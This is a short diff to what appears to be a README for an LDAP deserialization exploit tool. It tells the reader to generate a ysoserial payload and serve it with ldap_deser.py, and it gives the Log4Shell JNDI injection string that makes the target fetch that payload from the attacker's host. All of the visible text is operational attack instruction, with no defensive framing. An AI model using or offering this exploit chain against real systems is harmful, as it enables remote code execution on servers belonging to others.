@@ -9,7 +9,7 @@ python3 ldap_deser.py <port> <payload.ser>
 
 Generate the '.ser' payload with ysoserial(e.g. I used CommonsCollections6 since CommonsCollections5 didn't work on my machine), the run the command with you '.ser' file.
 
-Inject via Log4Shell:
+Inject via Log4Shell on target:
 
 ```
 ${jndi:ldap://<YOUR_IP>:<port>/anything}
